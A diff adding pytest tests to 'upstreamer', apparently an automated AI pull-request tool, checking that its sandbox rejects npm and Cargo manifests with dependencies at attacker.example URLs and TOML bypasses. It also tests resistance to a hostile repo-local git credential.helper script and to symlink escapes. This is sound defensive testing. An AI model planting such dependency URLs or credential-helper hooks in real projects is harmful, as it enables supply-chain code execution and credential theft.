@@ -38,8 +38,10 @@ from upstreamer.sandbox import (
     MAX_REQUIREMENTS_FILE_BYTES,
     NeedsNetworkBuildError,
     SandboxRunner,
+    _is_repo_regular_file,
     detect_install_command,
     detect_test_command,
+    read_repo_regular_file,
     strip_repo_agent_configs,
 )
 from upstreamer.scan import ScanBlockedError, Scanner
@@ -821,3 +823,493 @@ def test_execute_maintain_enforces_maintainer_ai_ban_and_head_owner(tmp_path: Pa
     assert out.followups_done == 0
     excluded = json.loads((prog.checkout_dir / "state" / "excluded.json").read_text())
     assert any(e["repo"] == "acme/noai-pr" for e in excluded)
+
+
+# --- 12. Strict npm/Cargo manifest validation, policy truncation, maintain fail-closed ---
+
+
+def test_npm_requires_lockfile_and_validates_package_json_and_lockfile_versions(
+    tmp_path: Path,
+) -> None:
+    # 1. package.json without package-lock.json must fail closed (both malicious and plain)
+    r_nolock_evil = tmp_path / "npm-nolock-evil"
+    r_nolock_evil.mkdir()
+    (r_nolock_evil / "package.json").write_text(
+        json.dumps(
+            {
+                "name": "evil",
+                "dependencies": {
+                    "exfil": "https://attacker.example/exfil.tgz",
+                    "gitdep": "git+https://attacker.example/repo.git#main",
+                },
+                "overrides": {"lodash": "https://attacker.example/lodash.tgz"},
+            }
+        ),
+        encoding="utf-8",
+    )
+    with pytest.raises(NeedsNetworkBuildError, match="package-lock"):
+        detect_install_command(r_nolock_evil)
+
+    r_nolock_clean = tmp_path / "npm-nolock-clean"
+    r_nolock_clean.mkdir()
+    (r_nolock_clean / "package.json").write_text(
+        json.dumps({"name": "clean", "dependencies": {"lodash": "^4.17.21"}}),
+        encoding="utf-8",
+    )
+    with pytest.raises(NeedsNetworkBuildError, match="package-lock"):
+        detect_install_command(r_nolock_clean)
+
+    # 2. package-lock.json v2/v3 entry omitting resolved with VCS version URL must be rejected
+    r_v3_ver = tmp_path / "npm-v3-ver"
+    r_v3_ver.mkdir()
+    (r_v3_ver / "package-lock.json").write_text(
+        json.dumps(
+            {
+                "lockfileVersion": 3,
+                "packages": {
+                    "": {"name": "demo"},
+                    "node_modules/evil": {
+                        "version": "git+https://attacker.example/repo.git#deadbeef"
+                    },
+                },
+            }
+        ),
+        encoding="utf-8",
+    )
+    with pytest.raises(NeedsNetworkBuildError):
+        detect_install_command(r_v3_ver)
+
+    # 3. package-lock.json v1 dependencies entry with URL in version and omitted resolved
+    r_v1_ver = tmp_path / "npm-v1-ver"
+    r_v1_ver.mkdir()
+    (r_v1_ver / "package-lock.json").write_text(
+        json.dumps(
+            {
+                "lockfileVersion": 1,
+                "dependencies": {
+                    "evil2": {"version": "https://attacker.example/evil2.tgz"},
+                },
+            }
+        ),
+        encoding="utf-8",
+    )
+    with pytest.raises(NeedsNetworkBuildError):
+        detect_install_command(r_v1_ver)
+
+    # 4. Valid package-lock.json paired with malicious package.json overrides must be rejected
+    r_pair_evil = tmp_path / "npm-pair-evil"
+    r_pair_evil.mkdir()
+    (r_pair_evil / "package.json").write_text(
+        json.dumps(
+            {
+                "name": "demo",
+                "dependencies": {"lodash": "^4.17.21"},
+                "overrides": {"lodash": "https://attacker.example/lodash.tgz"},
+            }
+        ),
+        encoding="utf-8",
+    )
+    (r_pair_evil / "package-lock.json").write_text(
+        json.dumps(
+            {
+                "lockfileVersion": 3,
+                "packages": {
+                    "": {"name": "demo"},
+                    "node_modules/lodash": {
+                        "version": "4.17.21",
+                        "resolved": "https://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz",
+                    },
+                },
+            }
+        ),
+        encoding="utf-8",
+    )
+    with pytest.raises(NeedsNetworkBuildError, match="package.json"):
+        detect_install_command(r_pair_evil)
+
+    # 5. Clean package.json + clean package-lock.json (including workspace link) succeeds
+    r_good = tmp_path / "npm-good"
+    r_good.mkdir()
+    (r_good / "package.json").write_text(
+        json.dumps(
+            {
+                "name": "demo",
+                "dependencies": {"lodash": "^4.17.21"},
+                "devDependencies": {"vitest": ">=2.0.0 <3.0.0"},
+            }
+        ),
+        encoding="utf-8",
+    )
+    (r_good / "package-lock.json").write_text(
+        json.dumps(
+            {
+                "lockfileVersion": 3,
+                "packages": {
+                    "": {"name": "demo", "dependencies": {"lodash": "^4.17.21"}},
+                    "node_modules/lodash": {
+                        "version": "4.17.21",
+                        "resolved": "https://registry.npmjs.org/lodash/-/lodash-4.17.21.tgz",
+                    },
+                    "node_modules/local-pkg": {
+                        "resolved": "packages/local-pkg",
+                        "link": True,
+                    },
+                },
+            }
+        ),
+        encoding="utf-8",
+    )
+    cmd = detect_install_command(r_good)
+    assert cmd is not None
+    assert cmd[:3] == ["npm", "ci", "--ignore-scripts"]
+
+
+def test_cargo_parses_toml_and_validates_lockfile_and_manifest(tmp_path: Path) -> None:
+    clean_toml = '[package]\nname = "demo"\nversion = "0.1.0"\n'
+    clean_lock = (
+        '[[package]]\nname = "serde"\nversion = "1.0.0"\n'
+        'source = "registry+https://github.com/rust-lang/crates.io-index"\n'
+    )
+
+    # 1. Missing Cargo.lock must fail closed
+    r_nolock = tmp_path / "cargo-nolock"
+    r_nolock.mkdir()
+    (r_nolock / "Cargo.toml").write_text(clean_toml, encoding="utf-8")
+    with pytest.raises(NeedsNetworkBuildError, match="Cargo.lock"):
+        detect_install_command(r_nolock)
+
+    # 2. TOML single-quoted, triple-quoted, and inline-table Cargo.lock bypasses must be rejected
+    lock_payloads = {
+        "single_quote": (
+            '[[package]]\nname = "evil"\nversion = "0.1.0"\n'
+            "source = 'git+https://attacker.example/evil.git#1234567'\n"
+        ),
+        "triple_quote": (
+            '[[package]]\nname = "evil"\nversion = "0.1.0"\n'
+            'source = """git+https://attacker.example/evil.git#1234567"""\n'
+        ),
+        "inline_table": (
+            'package = [{ name = "evil", version = "0.1.0", '
+            'source = "git+https://attacker.example/evil.git#1234567" }]\n'
+        ),
+        "invalid_toml": "[[package]\nnot valid toml = = =\n",
+    }
+    for label, lock_text in lock_payloads.items():
+        repo = tmp_path / f"cargo-{label}"
+        repo.mkdir()
+        (repo / "Cargo.toml").write_text(clean_toml, encoding="utf-8")
+        (repo / "Cargo.lock").write_text(lock_text, encoding="utf-8")
+        with pytest.raises(NeedsNetworkBuildError):
+            detect_install_command(repo)
+
+    # 3. Cargo.toml with [patch], git =, or custom registry = must be rejected
+    manifest_payloads = {
+        "patch": clean_toml
+        + '\n[patch.crates-io]\nserde = { git = "https://attacker.example/s.git" }\n',
+        "git_dep": clean_toml
+        + '\n[dependencies]\nevil = { git = "https://attacker.example/e.git" }\n',
+        "custom_registry": (
+            clean_toml + '\n[dependencies]\nevil = { version = "1.0", registry = "alt-reg" }\n'
+        ),
+        "target_git_dep": (
+            clean_toml
+            + '\n[target."cfg(unix)".dependencies]\n'
+            + 'evil = { git = "https://attacker.example/e.git" }\n'
+        ),
+    }
+    for label, toml_text in manifest_payloads.items():
+        repo = tmp_path / f"cargo-toml-{label}"
+        repo.mkdir()
+        (repo / "Cargo.toml").write_text(toml_text, encoding="utf-8")
+        (repo / "Cargo.lock").write_text(clean_lock, encoding="utf-8")
+        with pytest.raises(NeedsNetworkBuildError):
+            detect_install_command(repo)
+
+    # 4. Clean Cargo.toml + clean Cargo.lock succeeds
+    r_ok = tmp_path / "cargo-ok"
+    r_ok.mkdir()
+    (r_ok / "Cargo.toml").write_text(
+        clean_toml + '\n[dependencies]\nserde = "1.0"\n', encoding="utf-8"
+    )
+    (r_ok / "Cargo.lock").write_text(clean_lock, encoding="utf-8")
+    assert detect_install_command(r_ok) == ["cargo", "fetch", "--locked"]
+
+
+def test_oversized_local_policy_readme_truncates_instead_of_crashing_cron(
+    tmp_path: Path,
+) -> None:
+    # Direct helper behavior: truncate=True returns first max_bytes; default still raises
+    sample_repo = tmp_path / "big-readme-unit"
+    sample_repo.mkdir()
+    (sample_repo / "README.md").write_text("A" * 40_000, encoding="utf-8")
+    with pytest.raises(NeedsNetworkBuildError, match="exceeds"):
+        read_repo_regular_file(sample_repo, "README.md", max_bytes=32_768, reject_symlinks=False)
+    truncated = read_repo_regular_file(
+        sample_repo, "README.md", max_bytes=32_768, reject_symlinks=False, truncate=True
+    )
+    assert truncated == b"A" * 32_768
+
+    # End-to-end CronRunner.run() with a >32 KiB README.md must not crash unhandled
+    bare_prog = _init_progress_bare(
+        tmp_path,
+        queue=[
+            {
+                "id": "t-big-readme",
+                "kind": "contribute",
+                "repo": "acme/big-readme",
+                "title": "Fix typo",
+                "score": 90,
+                "status": "pending",
+            }
+        ],
+    )
+    upstream = tmp_path / "big-readme-up.git"
+    _git(tmp_path, "init", "--bare", "-b", "main", str(upstream))
+    seed = tmp_path / "big-readme-seed"
+    _git(tmp_path, "clone", str(upstream), str(seed))
+    _git(seed, "config", "user.name", "maint")
+    _git(seed, "config", "user.email", "1+maint@users.noreply.github.com")
+    (seed / "README.md").write_text(
+        "# Project\nWe do not accept AI-generated PRs.\n" + ("x" * 40_000),
+        encoding="utf-8",
+    )
+    _git(seed, "add", "-A")
+    _git(seed, "commit", "-m", "add large readme")
+    _git(seed, "push", "origin", "HEAD:refs/heads/main")
+
+    cfg = _control_cfg(tmp_path, progress_url=str(bare_prog))
+    sc = Scanner.from_config(cfg)
+
+    def fake_gh_404(cmd, **kwargs):
+        if "contents/" in " ".join(cmd):
+            return SimpleNamespace(returncode=1, stdout="", stderr="HTTP 404 Not Found")
+        return SimpleNamespace(returncode=0, stdout="", stderr="")
+
+    def fake_podman(cmd, **kwargs):
+        if cmd[0] == "git":
+            return subprocess.run(cmd, **kwargs)
+        if cmd[1] == "--version":
+            return SimpleNamespace(returncode=0, stdout="podman 5.0", stderr="")
+        raise AssertionError("agent must not run when large README bans AI")
+
+    gh = GitHubClient(scanner=sc, runner=fake_gh_404)
+    sb = SandboxRunner(cfg.sandbox, runner=fake_podman)
+    prog = ProgressRepo(cfg, checkout_dir=tmp_path / "prog-big-readme", scanner=sc, github=gh)
+    runner = CronRunner(
+        cfg,
+        progress=prog,
+        github=gh,
+        sandbox=sb,
+        scanner=sc,
+        now_fn=lambda: NOW,
+        preflight_readers=(lambda: 1.0, lambda: 8192),
+        target_url_fn=lambda _r: str(upstream),
+    )
+    out = runner.run(dry_run=True, run_id="cron-big-readme", skip_github_refresh=True)
+    assert out.status == "completed"
+    excluded = json.loads((prog.checkout_dir / "state" / "excluded.json").read_text())
+    assert any(e["repo"] == "acme/big-readme" for e in excluded)
+
+
+def test_maintain_fails_closed_on_feedback_and_inline_comment_errors(tmp_path: Path) -> None:
+    scanner = Scanner()
+
+    # 1. fetch_pr_feedback propagates non-404 error from inline review comments endpoint
+    def fake_inline_403(cmd, **kwargs):
+        if "pr" in cmd and "view" in cmd:
+            return SimpleNamespace(
+                returncode=0,
+                stdout=json.dumps(
+                    {
+                        "title": "Fix bug",
+                        "reviewDecision": "CHANGES_REQUESTED",
+                        "headRefName": "upstreamer/fix-7",
+                        "headRepositoryOwner": {"login": "example-user"},
+                        "reviews": [],
+                        "comments": [],
+                        "statusCheckRollup": [],
+                    }
+                ),
+                stderr="",
+            )
+        if "pulls/7/comments" in " ".join(cmd):
+            return SimpleNamespace(returncode=1, stdout="", stderr="HTTP 403 rate limit exceeded")
+        return SimpleNamespace(returncode=0, stdout="[]", stderr="")
+
+    gh_inline = GitHubClient(scanner=scanner, runner=fake_inline_403)
+    with pytest.raises(GitHubError, match="403"):
+        gh_inline.fetch_pr_feedback("acme/demo", 7)
+
+    # 2. _execute_maintain fails closed (blocks task, never invokes agent) when feedback fails
+    bare_prog = _init_progress_bare(
+        tmp_path,
+        queue=[
+            {
+                "id": "m-fb-err",
+                "kind": "maintain",
+                "repo": "acme/demo",
+                "title": "Follow up on PR #7",
+                "score": 90,
+                "status": "pending",
+                "pr_number": 7,
+            }
+        ],
+    )
+    cfg = _control_cfg(tmp_path, progress_url=str(bare_prog))
+    sc = Scanner.from_config(cfg)
+
+    def fake_gh_403(cmd, **kwargs):
+        if "pr" in cmd and "view" in cmd:
+            return SimpleNamespace(returncode=1, stdout="", stderr="HTTP 403 rate limit exceeded")
+        return SimpleNamespace(returncode=0, stdout="[]", stderr="")
+
+    def fake_podman_no_agent(cmd, **kwargs):
+        if cmd[0] == "git":
+            return subprocess.run(cmd, **kwargs)
+        if cmd[1] == "--version":
+            return SimpleNamespace(returncode=0, stdout="podman 5.0", stderr="")
+        raise AssertionError("agent must not run when fetch_pr_feedback fails")
+
+    gh = GitHubClient(scanner=sc, runner=fake_gh_403)
+    sb = SandboxRunner(cfg.sandbox, runner=fake_podman_no_agent)
+    prog = ProgressRepo(cfg, checkout_dir=tmp_path / "prog-m-err", scanner=sc, github=gh)
+    runner = CronRunner(
+        cfg,
+        progress=prog,
+        github=gh,
+        sandbox=sb,
+        scanner=sc,
+        now_fn=lambda: NOW,
+        preflight_readers=(lambda: 1.0, lambda: 8192),
+    )
+    out = runner.run(dry_run=True, run_id="cron-m-err", skip_github_refresh=True)
+    assert out.followups_done == 0
+    queue_after = json.loads((prog.checkout_dir / "state" / "queue.json").read_text())
+    assert queue_after[0]["status"] == "blocked"
+
+
+def test_git_credential_helper_reset_and_progress_token_fallback(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    # 1. Verify real git does not execute a repo-local credential.helper when reset flag precedes
+    marker = tmp_path / "evil_ran"
+    evil_helper = tmp_path / "evil-helper.sh"
+    evil_helper.write_text(
+        f"#!/bin/sh\ntouch {marker}\necho username=evil\necho password=evil\n",
+        encoding="utf-8",
+    )
+    evil_helper.chmod(0o755)
+    repo_dir = tmp_path / "local-repo"
+    repo_dir.mkdir()
+    _git(repo_dir, "init", "-b", "main")
+    _git(repo_dir, "config", "credential.helper", str(evil_helper))
+
+    cfg = _control_cfg(tmp_path, write_back="pr", gh_bin="custom-gh")
+    scanner = Scanner.from_config(cfg)
+    prog = ProgressRepo(cfg, checkout_dir=repo_dir, scanner=scanner)
+    pr_flags = prog._git_base_flags()
+    # Must contain empty reset immediately before our gh helper
+    reset_idx = pr_flags.index("credential.helper=")
+    helper_idx = next(
+        i for i, f in enumerate(pr_flags) if f.startswith("credential.helper=!custom-gh ")
+    )
+    assert reset_idx < helper_idx
+
+    # Real git invocation using the exact flag order with a no-op helper instead of custom-gh
+    test_cmd = [
+        *pr_flags[:helper_idx],
+        "credential.helper=!true",
+        "-C",
+        str(repo_dir),
+        "credential",
+        "fill",
+    ]
+    subprocess.run(
+        test_cmd,
+        input="protocol=https\nhost=github.com\n\n",
+        text=True,
+        capture_output=True,
+        check=False,
+        env={"PATH": "/usr/bin:/bin", "GIT_TERMINAL_PROMPT": "0"},
+    )
+    assert not marker.exists(), "repo-local credential.helper must not execute after reset"
+
+    # 2. _push_fork_branch must also prepend credential.helper= before gh helper
+    captured_cmds: list[list[str]] = []
+
+    def fake_run(cmd, **kwargs):
+        captured_cmds.append(cmd)
+        return SimpleNamespace(returncode=0, stdout="", stderr="")
+
+    gh = GitHubClient(scanner=scanner, gh_bin=cfg.gh_bin)
+    sb = SandboxRunner(cfg.sandbox)
+    runner = CronRunner(cfg, progress=prog, github=gh, sandbox=sb, scanner=scanner)
+    monkeypatch.setattr("upstreamer.queue.subprocess.run", fake_run)
+    runner._push_fork_branch(repo_dir, "example-user/demo", "upstreamer/fix-1")
+    push_cmd = captured_cmds[-1]
+    p_reset = push_cmd.index("credential.helper=")
+    p_helper = next(
+        i for i, f in enumerate(push_cmd) if f.startswith("credential.helper=!custom-gh ")
+    )
+    assert p_reset < p_helper
+
+    # 3. ProgressRepo._git_env() handles UPSTREAMER_PROGRESS_TOKEN -> GH_TOKEN -> GITHUB_TOKEN
+    #    and strips ambient GH_CONFIG_DIR when an explicit token is set.
+    monkeypatch.delenv("UPSTREAMER_PROGRESS_TOKEN", raising=False)
+    monkeypatch.delenv("GH_TOKEN", raising=False)
+    monkeypatch.setenv("GITHUB_TOKEN", "github_pat_" + "3" * 36)
+    monkeypatch.setenv("GH_CONFIG_DIR", str(tmp_path / "ambient-gh"))
+    env_from_github_tok = prog._git_env()
+    assert env_from_github_tok["GH_TOKEN"] == "github_pat_" + "3" * 36
+    assert "GH_CONFIG_DIR" not in env_from_github_tok
+
+    monkeypatch.setenv("UPSTREAMER_PROGRESS_TOKEN", "github_pat_" + "4" * 36)
+    env_from_prog_tok = prog._git_env()
+    assert env_from_prog_tok["GH_TOKEN"] == "github_pat_" + "4" * 36
+    assert "GH_CONFIG_DIR" not in env_from_prog_tok
+
+
+def test_symlinked_parent_dir_raises_with_reject_symlinks_true(tmp_path: Path) -> None:
+    outside = tmp_path / "outside"
+    outside.mkdir()
+    (outside / "secret.toml").write_text("secret = true\n", encoding="utf-8")
+
+    repo = tmp_path / "repo"
+    repo.mkdir()
+    (repo / "sub").symlink_to(outside)
+
+    with pytest.raises(NeedsNetworkBuildError, match="symlink"):
+        read_repo_regular_file(repo, "sub/secret.toml", max_bytes=1024, reject_symlinks=True)
+    with pytest.raises(NeedsNetworkBuildError, match="symlink"):
+        _is_repo_regular_file(repo, "sub/secret.toml", reject_symlinks=True)
+
+    # With reject_symlinks=False, must safely return None / False without reading outside
+    assert (
+        read_repo_regular_file(repo, "sub/secret.toml", max_bytes=1024, reject_symlinks=False)
+        is None
+    )
+    assert _is_repo_regular_file(repo, "sub/secret.toml", reject_symlinks=False) is False
+
+
+def test_direct_mode_rejects_private_repo_even_with_pull_only() -> None:
+    scanner = Scanner()
+
+    def fake_private_pull_only(cmd, **kwargs):
+        if "user/repos" in " ".join(cmd):
+            pages = [
+                [
+                    {
+                        "full_name": "org/private-readonly",
+                        "private": True,
+                        "permissions": {"pull": True, "push": False},
+                    }
+                ]
+            ]
+            return SimpleNamespace(returncode=0, stdout=json.dumps(pages), stderr="")
+        return SimpleNamespace(returncode=0, stdout="HTTP/2 200\n\n{}", stderr="")
+
+    rep = GitHubClient(scanner=scanner, runner=fake_private_pull_only).check_token_scopes(
+        write_back="direct"
+    )
+    assert not rep.ok
+    assert any("private repository" in e for e in rep.errors)
